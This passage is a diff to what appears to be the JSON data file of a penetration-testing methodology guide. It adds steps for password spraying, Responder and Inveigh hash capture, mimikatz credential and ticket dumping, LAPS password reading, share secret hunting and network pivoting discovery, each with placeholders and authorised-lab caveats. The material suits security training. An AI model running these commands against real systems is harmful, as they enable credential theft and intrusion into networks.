@@ -1033,6 +1033,46 @@
      "tables": []
     },
     {
+     "id": "nmap-alternative-ping-sweep",
+     "title": "Alternative ping sweep",
+     "rawTitle": "Alternative ping sweep",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "nmap-26",
+       "n": "26",
+       "title": "Confirm live hosts with fping",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "fping -a -g <TARGET_IP>/24 2>/dev/null\nfping -c 2 -t 500 <TARGET_IP> <DOMAIN_CONTROLLER_IP>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "`fping` is not part of a default Kali install (`sudo apt install fping`). ICMP is often filtered, so a negative result is not proof that a host is down. No sweep was run for this note.",
+        "lookFor": "one line per responding address from `-a`, and packet loss / RTT from `-c`.",
+        "decision": "ICMP blocked → fall back to the TCP/UDP sweeps in Step 03 and Step 10 rather than concluding the host is offline.",
+        "next": "feed the live list into the targeted version scan (Step 06).",
+        "mistake": "trusting a CIDR sweep on a network that rate-limits or drops ICMP; verify with a TCP scan.",
+        "evidence": "the fping output with the address range and timestamp."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "nmap",
+       "tags": [
+        "nmap"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
      "id": "nmap-references",
      "title": "References",
      "rawTitle": "16. References",
@@ -1061,8 +1101,8 @@
      "tables": []
     }
    ],
-   "stepCount": 25,
-   "commandCount": 24
+   "stepCount": 26,
+   "commandCount": 25
   },
   {
    "id": "4011e51238b581bbadcbe10d66d5ce31",
@@ -1919,6 +1959,77 @@
      "tables": []
     },
     {
+     "id": "smb-secret-discovery-on-shares",
+     "title": "Secret discovery on shares",
+     "rawTitle": "Secret discovery on shares",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "smb-22",
+       "n": "22",
+       "title": "Snaffler for credential-shaped files",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "windows",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "powershell",
+         "code": ".\\Snaffler.exe -s -d <DOMAIN> -o <OUTPUT_FILE>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "`Snaffler.exe` is not installed here; it runs from a Windows host with read access to the shares. No share was scanned for this note.",
+        "lookFor": "files flagged as containing passwords, keys, tokens or configuration snippets.",
+        "decision": "a hit in a script or config → capture the account and try it on SMB/AD; a hit in a share you already own → check whether it is reused elsewhere.",
+        "next": "retrieve the file with `smbclient` (Step 12) and validate the credential.",
+        "mistake": "treating every hit as a credential — Snaffler also flags benign words; read the context before using it.",
+        "evidence": "the Snaffler log with the file path and the match reason."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "smb",
+       "tags": [
+        "smb"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "smb-23",
+       "n": "23",
+       "title": "Interactive recursive download with smbclient",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "smbclient -U '<DOMAIN>/<USERNAME>%<PASSWORD>' //<TARGET_IP>/<SHARE_NAME>\nsmb: \\> recurse ON\nsmb: \\> prompt OFF\nsmb: \\> mget *"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "the `smb: \\>` prompt followed by each file being retrieved without a confirmation question.",
+        "decision": "need the whole tree → the interactive form above; need a single command for a script → use the `-c 'recurse ON; prompt OFF; mget *'` form from Step 11.",
+        "next": "triage what you pulled (Step 13).",
+        "mistake": "running `mget *` before setting `prompt OFF` — smbclient asks about every file and the transfer stalls.",
+        "evidence": "the session transcript and the downloaded directory listing."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "smb",
+       "tags": [
+        "smb"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
      "id": "smb-references",
      "title": "References",
      "rawTitle": "M. References",
@@ -1948,8 +2059,8 @@
      "tables": []
     }
    ],
-   "stepCount": 21,
-   "commandCount": 18
+   "stepCount": 23,
+   "commandCount": 20
   },
   {
    "id": "4011e51238b581df8e65eb2517720af2",
@@ -6343,6 +6454,173 @@
      "tables": []
     },
     {
+     "id": "active-directory-additional-ad-tools",
+     "title": "Additional AD tools",
+     "rawTitle": "Additional AD tools",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "active-directory-25",
+       "n": "25",
+       "title": "Find SPNs with setspn",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "windows",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "cmd",
+         "code": "setspn -Q */*\nsetspn -L <TARGET_USER>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "service principal names registered to user accounts (rather than machine accounts).",
+        "decision": "an SPN on a user account → that account is a kerberoasting candidate (Step 09). No SPN → check AS-REP roastable accounts (Step 12).",
+        "next": "request the TGS with `impacket-GetUserSPNs` and crack offline.",
+        "mistake": "roasting every SPN including machine accounts — those tickets are not useful and burn time.",
+        "evidence": "the `setspn -Q` output showing the account and its SPN."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "kerberos",
+       "tags": [
+        "kerberos",
+        "ad"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "active-directory-26",
+       "n": "26",
+       "title": "Enumerate AD over LDAP with windapsearch",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "python3 windapsearch.py -d <DOMAIN> --dc <DOMAIN_CONTROLLER_IP> -u '<USERNAME>' -p '<PASSWORD>' --users\npython3 windapsearch.py -d <DOMAIN> --dc <DOMAIN_CONTROLLER_IP> -u '<USERNAME>' -p '<PASSWORD>' --groups\npython3 windapsearch.py -d <DOMAIN> --dc <DOMAIN_CONTROLLER_IP> -u '<USERNAME>' -p '<PASSWORD>' --computers --admins"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "`windapsearch.py` needs a source checkout (`git clone https://github.com/ropnop/windapsearch`) and its Python dependencies; it is not installed by default. No queries were run for this note.",
+        "lookFor": "user lists, group membership and privileged computer objects returned over LDAP.",
+        "decision": "use windapsearch when you want quick LDAP-side enumeration before dropping a collector; switch to BloodHound when you need relationship paths.",
+        "next": "feed interesting users into kerberoasting or spraying (Steps 09 and 29).",
+        "mistake": "pointing `--dc` at a hostname that does not resolve — set `/etc/hosts` first (Step 02).",
+        "evidence": "the query and its user/group output, saved to your notes."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "ad",
+       "tags": [
+        "ad"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "active-directory-27",
+       "n": "27",
+       "title": "LAPS rights and computers with PowerView",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "windows",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "powershell",
+         "code": "Import-Module .\\PowerView.ps1\nFind-LAPSDelegatedGroups\nFind-AdmPwdExtendedRights -Identity <TARGET_HOST>\nGet-LAPSComputers"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "`PowerView.ps1` (from PowerSploit) must be imported on a domain-joined Windows host; execution policy may need `powershell -ep bypass`. LAPS attributes are readable only by delegated principals. No domain was queried for this note.",
+        "lookFor": "the groups delegated to read LAPS, the principals with extended rights on a computer, and the computer/LAPS password listing.",
+        "decision": "delegated group containing your account → read the LAPS password and authenticate as the local administrator; no rights → look for another path in BloodHound.",
+        "next": "validate the local admin credential with NetExec or Evil-WinRM.",
+        "mistake": "assuming LAPS is deployed everywhere — `Get-LAPSComputers` returns nothing on domains using a different solution.",
+        "evidence": "the delegated-groups output and the computer name you targeted."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "ad",
+       "tags": [
+        "ad"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "active-directory-28",
+       "n": "28",
+       "title": "Domain password spray with DomainPasswordSpray",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "windows",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "powershell",
+         "code": "Import-Module .\\DomainPasswordSpray.ps1\nInvoke-DomainPasswordSpray -UserList <USERLIST> -Password '<PASSWORD>' -Domain <DOMAIN>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "`DomainPasswordSpray.ps1` (dafthack) and a user list are needed; read the lockout policy (Step 06) first. This is one password per user, not a brute force. No spray was run for this note.",
+        "lookFor": "successful authentications and any accounts locked out by the attempt.",
+        "decision": "a hit → validate and enumerate with that account; several lockouts → stop immediately and raise the threshold with the client.",
+        "next": "Step 29 for the Linux-side equivalent with NetExec.",
+        "mistake": "using a password list instead of a single password — that is a brute force and will lock accounts.",
+        "evidence": "the user list, the single password used and the result output."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "ad",
+       "tags": [
+        "ad"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "active-directory-29",
+       "n": "29",
+       "title": "Generic domain password spray with NetExec",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "nxc smb <TARGET_IP> -u <USERLIST> -p '<PASSWORD>' --continue-on-success\ncrackmapexec smb <TARGET_IP> -u <USERLIST> -p '<PASSWORD>' --continue-on-success"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "lines marked `Pwn3d!` for the accounts where the single password worked.",
+        "decision": "use this when you have no Windows foothold for the PowerShell script; the second line is the deprecated CrackMapExec spelling with identical arguments.",
+        "next": "authenticate as the successful user and continue enumeration.",
+        "mistake": "dropping `--continue-on-success` — NetExec then stops at the first valid credential and you lose the rest of the results.",
+        "evidence": "the spray output and the lockout policy you checked beforehand."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "ad",
+       "tags": [
+        "ad"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
      "id": "active-directory-references",
      "title": "References",
      "rawTitle": "14. References",
@@ -6373,8 +6651,8 @@
      "tables": []
     }
    ],
-   "stepCount": 25,
-   "commandCount": 23
+   "stepCount": 30,
+   "commandCount": 28
   },
   {
    "id": "4081e51238b58124ad5de20e1c30a59f",
@@ -9785,6 +10063,110 @@
      "tables": []
     },
     {
+     "id": "passwords-capture-and-reuse-without-cracking",
+     "title": "Capture and reuse without cracking",
+     "rawTitle": "Capture and reuse without cracking",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "passwords-13",
+       "n": "13",
+       "title": "Capture NetNTLMv2 with Responder",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "responder -I <INTERFACE> -wrf -v\n# captures are written under /usr/share/responder/logs/ as NetNTLMv2 captures"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "`responder` must be installed (`sudo apt install responder` on Kali, or from the upstream repository) and the listening interface must be on the same broadcast domain as the victims. Poisoning is noisy and is only for authorised labs. No capture was run for this note.",
+        "lookFor": "a `[SMB] NTLMv2-SSP Client` line with a username and a hash file path.",
+        "decision": "captured hash → crack offline with hashcat `-m 5600` (Step 04), or relay it on SMB if signing is disabled. No capture → check the interface and broadcast domain.",
+        "next": "Step 04, or the relay steps on the SMB page.",
+        "mistake": "running Responder on an interface that is not on the victim segment — it will see no poisonable traffic.",
+        "evidence": "the capture line, the hash file name and your scope authorisation."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "passwords",
+       "tags": [
+        "passwords"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "passwords-14",
+       "n": "14",
+       "title": "Capture NetNTLMv2 with Inveigh on Windows",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "windows",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "powershell",
+         "code": "Import-Module .\\Inveigh.ps1\nInvoke-Inveigh -ConsoleOutput Y -LLMNR Y -NBNS Y -mDNS Y -SMB Y -IP <ATTACKER_IP>\nGet-Inveigh"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "`Inveigh.ps1` must be uploaded to a Windows host in the target broadcast domain; execution policy may require `powershell -ep bypass`, and a capture may need local admin. No capture was run for this note.",
+        "lookFor": "captured NetNTLMv2 challenges in the console or from `Get-Inveigh`.",
+        "decision": "use Inveigh when you already have a Windows foothold and cannot run a Linux responder; otherwise prefer Responder.",
+        "next": "copy the challenge to a file and crack with `-m 5600` (Step 04).",
+        "mistake": "forgetting to import the module before invoking it, or pointing `-IP` at the victim instead of your own host.",
+        "evidence": "the capture output and the host that collected it."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "passwords",
+       "tags": [
+        "passwords"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "passwords-15",
+       "n": "15",
+       "title": "Review logon credentials and tickets with mimikatz",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "windows",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "powershell",
+         "code": ".\\mimikatz.exe \"privilege::debug\" \"sekurlsa::logonpasswords\" exit\n.\\mimikatz.exe \"privilege::debug\" \"kerberos::list /export\" exit"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "`mimikatz.exe` must be present on the Windows host and normally needs local administrator / debug privilege. Credential Guard, LSASS protection or EDR can block the memory reads. Nothing was executed against a live host for this note.",
+        "lookFor": "cleartext passwords / NTLM hashes under `sekurlsa`, and exported <code>.kirbi ticket files.",
+        "decision": "a recovered NTLM hash can be passed with NetExec/Impacket; an exported ticket can be reused with `kerberos::ptt` without cracking.",
+        "next": "validate the credential on SMB, or reuse the ticket for Kerberos authentication.",
+        "mistake": "assuming every logon session has a cleartext password — modern Windows often stores only a hash or a ticket.",
+        "evidence": "the redacted mimikatz output and the account it belonged to."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "passwords",
+       "tags": [
+        "passwords"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
      "id": "passwords-references",
      "title": "References",
      "rawTitle": "I. References",
@@ -9813,8 +10195,8 @@
      "tables": []
     }
    ],
-   "stepCount": 12,
-   "commandCount": 12
+   "stepCount": 15,
+   "commandCount": 15
   },
   {
    "id": "4011e51238b58177854fcfe83c31ef5d",
@@ -11694,6 +12076,79 @@
      "tables": []
     },
     {
+     "id": "windows-privesc-defender-and-applocker-posture",
+     "title": "Defender and AppLocker posture",
+     "rawTitle": "Defender and AppLocker posture",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "windows-privesc-20",
+       "n": "20",
+       "title": "Check Windows Defender status",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "windows",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "powershell",
+         "code": "Get-MpComputerStatus | Select-Object AntivirusEnabled, RealTimeProtectionEnabled, AntispywareEnabled, IsTamperProtected"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`True`/`False` for each protection flag on the target host.",
+        "decision": "real-time protection enabled → expect payloads and tools to be blocked; plan around it or use an approved bypass. Disabled → fewer obstacles, but still log your actions.",
+        "next": "read the effective AppLocker policy (Step 21) before executing anything.",
+        "mistake": "assuming the host matches your lab image — query the actual state before choosing a technique.",
+        "evidence": "the cmdlet output showing the protection flags."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "windows",
+       "tags": [
+        "windows",
+        "privesc"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "windows-privesc-21",
+       "n": "21",
+       "title": "Read the effective AppLocker policy",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "windows",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "powershell",
+         "code": "Get-AppLockerPolicy -Effective | Select-Object -ExpandProperty RuleCollections"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "the `AppLocker` PowerShell module and appropriate permissions are needed to read the effective policy; this cmdlet-only query was not run against a live host for this note.",
+        "lookFor": "the rule collections and their enforcement mode (`Enforce` vs `AuditOnly`).",
+        "decision": "enforced rules block unsigned binaries from user-writable paths → use a signed binary or an allowed location. Audit-only → execution is logged but not blocked.",
+        "next": "pick an execution path that fits the policy, then verify with `whoami`.",
+        "mistake": "reading the local GPO instead of the effective policy — merged domain rules can differ.",
+        "evidence": "the `-Effective` output and the enforcement mode you relied on."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "windows",
+       "tags": [
+        "windows",
+        "privesc"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
      "id": "windows-privesc-references",
      "title": "References",
      "rawTitle": "P. References",
@@ -11723,8 +12178,8 @@
      "tables": []
     }
    ],
-   "stepCount": 19,
-   "commandCount": 19
+   "stepCount": 21,
+   "commandCount": 21
   },
   {
    "id": "4011e51238b5813487d6e445c4d80a9c",
@@ -13405,70 +13860,400 @@
    "tags": [
     "pivoting"
    ],
-   "description": "reach a host your Kali cannot route to — by making a host you already control carry the traffic. Pick the smallest tunnel that answers the question, and know which side listens.",
+   "description": "reach a host your Kali cannot route to — by making a host you already control carry the traffic. This is the full pivoting library: discovery, tunnels, proxies, routing, six complete exam-style scenarios, and rollback. Pick the smallest technique that answers the question, and know which side listens.",
    "intro": [],
    "sections": [
     {
-     "id": "tunneling-which-tunnel",
-     "title": "Which tunnel?",
-     "rawTitle": "Which tunnel?",
+     "id": "tunneling-quick-pivoting-decision-tree",
+     "title": "Quick Pivoting Decision Tree",
+     "rawTitle": "1. Quick Pivoting Decision Tree",
      "blocks": [
+      {
+       "type": "h3",
+       "text": "Standard variables used on this page"
+      },
       {
        "type": "table",
        "headers": [
-        "Situation",
-        "Use",
-        "Listens on"
+        "Variable",
+        "Meaning",
+        "Example"
        ],
        "rows": [
         [
-         "One port on the pivot's [localhost](http://localhost)",
-         "`ssh -L` (Step 01)",
-         "Kali"
+         "`ATTACKER_IP`",
+         "Attacker machine IP (Kali, listening for callbacks)",
+         "`10.10.14.5`"
         ],
         [
-         "Expose a Kali service to the target network",
-         "`ssh -R` (Step 02)",
-         "pivot / target"
+         "`PIVOT_IP`",
+         "Compromised machine that carries your traffic",
+         "`10.10.10.50`"
         ],
         [
-         "Many ports, many hosts",
-         "SOCKS: `ssh -D` or chisel (Steps 03-06)",
-         "Kali"
+         "`INTERNAL_IP`",
+         "Internal target you cannot currently reach",
+         "`172.16.1.20`"
         ],
         [
-         "Whole subnet, no per-tool flags",
-         "`sshuttle` (Step 10)",
-         "Kali (needs root)"
+         "`INTERNAL_SUBNET`",
+         "Internal network in CIDR form",
+         "`172.16.1.0/24`"
         ],
         [
-         "No SSH, quick single relay",
-         "`socat` (Step 08)",
-         "Kali"
+         "`TARGET_PORT`",
+         "Service port on the internal target",
+         "`445`"
         ],
         [
-         "Windows pivot, no extra binaries",
-         "`netsh portproxy` (Step 09)",
-         "Windows pivot"
+         "`LOCAL_PORT`",
+         "Port that listens on the attacker machine",
+         "`4444`"
+        ],
+        [
+         "`REMOTE_PORT`",
+         "Port that listens on the pivot / remote side",
+         "`8080`"
+        ],
+        [
+         "`SOCKS_PORT`",
+         "Local SOCKS proxy port",
+         "`1080`"
+        ],
+        [
+         "`INTERFACE`",
+         "Interface used for forwarding or routing",
+         "`tun0`"
         ]
        ]
       },
       {
        "type": "p",
-       "text": "**Two questions before any tunnel:** *what does the pivot reach that Kali does not?* and *which direction is the connection allowed?* Most failures are a listener bound to `127.0.0.1` when the client connects from outside."
+       "text": "**Two questions before any tunnel:** *what does the pivot reach that Kali does not?* and *which direction is the connection allowed?* Most failures are a listener bound to `127.0.0.1` while the client connects from outside, or a tunnel that opens successfully but has no route behind it."
+      },
+      {
+       "type": "table",
+       "headers": [
+        "Question",
+        "Use",
+        "Listens on",
+        "Root / admin?"
+       ],
+       "rows": [
+        [
+         "One internal TCP port, SSH available",
+         "`ssh -L` (Step 07)",
+         "Kali `127.0.0.1`",
+         "no"
+        ],
+        [
+         "Make a Kali service reachable inside",
+         "`ssh -R` (Step 08)",
+         "pivot / inside",
+         "server config"
+        ],
+        [
+         "Many TCP ports or hosts",
+         "`ssh -D` + proxychains (Steps 09, 58)",
+         "Kali `<SOCKS_PORT>`",
+         "no"
+        ],
+        [
+         "No SSH, outbound only",
+         "Chisel reverse SOCKS (Steps 15-16)",
+         "Kali `1080`",
+         "no"
+        ],
+        [
+         "Whole subnet, transparent routing",
+         "Ligolo-ng (Steps 23-30)",
+         "TUN on Kali",
+         "yes"
+        ],
+        [
+         "Windows pivot, no third-party binary",
+         "`netsh portproxy` (Step 31)",
+         "pivot",
+         "yes"
+        ],
+        [
+         "One port, native tools only",
+         "socat / Netcat (Steps 38-44)",
+         "chosen side",
+         "no"
+        ],
+        [
+         "Meterpreter session already open",
+         "`portfwd` for a port, `autoroute` for a subnet (Steps 51-57)",
+         "Kali / session",
+         "no"
+        ],
+        [
+         "Need UDP",
+         "None of the SOCKS tools carry UDP; use Ligolo-ng TUN or sshuttle",
+         "kernel route",
+         "root"
+        ]
+       ]
+      },
+      {
+       "type": "p",
+       "text": "**TCP vs UDP:** `ssh -L/-R/-D`, Chisel, proxychains, Netsh portproxy, Meterpreter `portfwd` and the SOCKS proxy module are **TCP only**. Ligolo-ng TUN and sshuttle route at the network layer and can carry UDP as well as TCP. Never conclude a host is down because an ICMP or UDP probe failed through a SOCKS proxy."
       }
      ],
      "tables": []
     },
     {
-     "id": "tunneling-ssh-tunnels",
-     "title": "SSH tunnels",
-     "rawTitle": "A. SSH tunnels",
+     "id": "tunneling-network-discovery",
+     "title": "Network Discovery",
+     "rawTitle": "2. Network Discovery",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "tunneling-12",
+       "n": "01",
+       "title": "Identify interfaces and addresses",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "either",
+       "status": "Syntax Checked",
+       "statusRaw": "Syntax Checked",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "# Linux pivot\nip -br addr\nip -4 addr show <INTERFACE>\nifconfig -a"
+        },
+        {
+         "lang": "cmd",
+         "code": ":: Windows pivot\nipconfig /all"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Identify the pivot's network interfaces and addresses to find the internal-facing side.",
+        "prereqs": "Access to the stated execution context and the tool shown in the command block; no extra privilege is required for the listed flags.",
+        "lookFor": "a second interface with an address in a different range — that is your route into the internal network.",
+        "decision": "only one interface → check the routing table (Step 02) before declaring the pivot a dead end; a second subnet can sit on the same NIC as a secondary address.",
+        "next": "map that subnet with Step 05.",
+        "mistake": "assuming the interface you arrived on is the only one. `ip -br addr` and `ipconfig /all` both show secondary addresses.",
+        "evidence": "the interface/address listing with the pivot host name."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-13",
+       "n": "02",
+       "title": "Inspect the routing table",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "either",
+       "status": "Syntax Checked",
+       "statusRaw": "Syntax Checked",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "ip route\nip route get <INTERNAL_IP>"
+        },
+        {
+         "lang": "cmd",
+         "code": "route print"
+        },
+        {
+         "lang": "powershell",
+         "code": "Get-NetRoute | Select-Object DestinationPrefix, NextHop, InterfaceIndex"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Inspect the pivot's routes to learn which interface reaches the internal network.",
+        "prereqs": "Access to the stated execution context and the tool shown in the command block; no extra privilege is required for the listed flags.",
+        "lookFor": "a directly connected network (`dev <INTERFACE> scope link` / `On-link`) that is not your attack network.",
+        "decision": "`ip route get <INTERNAL_IP>` names the egress interface — that is the interface all later forwards must use.",
+        "next": "confirm with ARP/neighbour discovery (Step 03).",
+        "mistake": "reading routes from Kali. Run this **on the pivot**; only the pivot knows its own internal routes.",
+        "evidence": "the routing table showing the internal subnet and its interface."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-14",
+       "n": "03",
+       "title": "ARP and neighbour discovery",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "either",
+       "status": "Syntax Checked",
+       "statusRaw": "Syntax Checked",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "ip neigh show dev <INTERFACE>\narp -a"
+        },
+        {
+         "lang": "cmd",
+         "code": "arp -a"
+        },
+        {
+         "lang": "powershell",
+         "code": "Get-NetNeighbor | Select-Object IPAddress, LinkLayerAddress, State, InterfaceIndex"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "List resolved neighbours to confirm that internal hosts are on-link and reachable.",
+        "prereqs": "Access to the stated execution context and the tool shown in the command block; no extra privilege is required for the listed flags.",
+        "lookFor": "live neighbours in the internal range; `REACHABLE`/`STALE` entries are hosts that answered recently.",
+        "decision": "neighbours with no port scan result yet → probe those addresses first (Step 05). No neighbours → the interface may be unplugged or isolated.",
+        "next": "test a known internal address with `ping`.",
+        "mistake": "treating `INCOMPLETE` as a live host — it means ARP did not resolve.",
+        "evidence": "the neighbour table with the pivot's interface named."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-15",
+       "n": "04",
+       "title": "Listening ports and established connections",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "either",
+       "status": "Syntax Checked",
+       "statusRaw": "Syntax Checked",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "ss -tulpn\nss -tnp state established"
+        },
+        {
+         "lang": "cmd",
+         "code": "netstat -ano"
+        },
+        {
+         "lang": "powershell",
+         "code": "Get-NetTCPConnection -State Listen | Select-Object LocalAddress, LocalPort, OwningProcess"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Read live sockets to discover internal services without scanning blindly.",
+        "prereqs": "Access to the stated execution context and the tool shown in the command block; no extra privilege is required for the listed flags.",
+        "lookFor": "services bound to the internal interface and existing connections to internal addresses — they reveal reachable hosts and ports without scanning.",
+        "decision": "an established connection to `<INTERNAL_IP>:<TARGET_PORT>` proves reachability; start with that port instead of a full scan.",
+        "next": "verify with a direct connection through the tunnel you choose.",
+        "mistake": "scanning blindly when a live socket already gave you the answer.",
+        "evidence": "the socket listing showing the internal address and port."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-16",
+       "n": "05",
+       "title": "Find the internal subnet and test reachability",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "pivot",
+       "status": "Syntax Checked",
+       "statusRaw": "Syntax Checked",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "# Derive the subnet from the pivot's own address, then test a few hosts\nip -4 -o addr show <INTERFACE>\nping -c 2 -W 1 <INTERNAL_IP>\nfor h in 1 2 5 10 20 50 100 254; do ping -c 1 -W 1 \"${INTERNAL_IP%.*}.$h\" >/dev/null && echo \"alive: ${INTERNAL_IP%.*}.$h\"; done"
+        },
+        {
+         "lang": "powershell",
+         "code": "1..254 | ForEach-Object { $a = \"<INTERNAL_IP>\"; $h = $a.Substring(0, $a.LastIndexOf('.')) + \".$_\"; if (Test-Connection -Count 1 -Quiet -TimeoutSeconds 1 $h) { $h } }"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Derive the internal CIDR from the pivot and confirm that hosts respond.",
+        "prereqs": "Access to the stated execution context and the tool shown in the command block; no extra privilege is required for the listed flags.",
+        "lookFor": "responding addresses around `<INTERNAL_IP>` and the prefix length from the pivot's address.",
+        "decision": "ICMP blocked but TCP likely open → use `nc -vz <INTERNAL_IP> <TARGET_PORT>` or `ss` evidence instead; do not conclude the host is down.",
+        "next": "register the range as `<INTERNAL_SUBNET>` for Ligolo-ng or sshuttle.",
+        "mistake": "using the pivot's own `/24` when the internal network is actually a `/16` or a secondary subnet.",
+        "evidence": "the derived CIDR and the list of responding hosts."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-17",
+       "n": "06",
+       "title": "Check whether IP forwarding is enabled",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "either",
+       "status": "Syntax Checked",
+       "statusRaw": "Syntax Checked",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "sysctl net.ipv4.ip_forward\ncat /proc/sys/net/ipv4/ip_forward"
+        },
+        {
+         "lang": "powershell",
+         "code": "(Get-ItemProperty -Path 'HKLM:\\SYSTEM\\CurrentControlSet\\Services\\Tcpip\\Parameters' -Name IPEnableRouter).IPEnableRouter"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Check the kernel or registry forwarding flag before relying on a routed pivot.",
+        "prereqs": "Access to the stated execution context and the tool shown in the command block; no extra privilege is required for the listed flags.",
+        "lookFor": "`net.ipv4.ip_forward = 1` on Linux, or `IPEnableRouter = 1` on Windows.",
+        "decision": "value is 0 → a relay that only forwards an application port may still work, but routing an entire subnet needs forwarding enabled (Steps 45 and 34).",
